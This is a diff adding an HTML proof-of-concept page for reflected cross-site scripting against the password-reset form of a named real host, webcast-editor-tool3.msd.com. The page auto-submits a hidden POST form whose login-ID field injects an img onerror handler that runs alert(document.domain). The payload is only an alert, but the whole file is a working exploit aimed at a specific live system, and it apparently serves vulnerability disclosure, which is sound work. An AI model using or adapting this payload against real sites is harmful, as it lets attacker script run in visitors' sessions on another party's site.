@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html lang="en">
+<head><meta charset="utf-8"><title>MSD Webcast forgotpwd.asp — Reflected XSS PoC</title></head>
+<body>
+<h1>Reflected XSS PoC — webcast-editor-tool3.msd.com</h1>
+<p>Submitting automatically. An alert with origin <b>webcast-editor-tool3.msd.com</b> appears.</p>
+<form id="poc" method="POST" action="https://webcast-editor-tool3.msd.com/user/login/forgotpwd.asp"
+      enctype="application/x-www-form-urlencoded">
+  <input type="hidden" name="txtUserLogonID" value='x"><img src=x onerror="alert(document.domain)">'>
+  <input type="hidden" name="hdnSave" value="save">
+  <input type="hidden" name="btnUserRequest" value="Send Password">
+</form>
+<script>document.getElementById('poc').submit();</script>
+</body>
+</html>
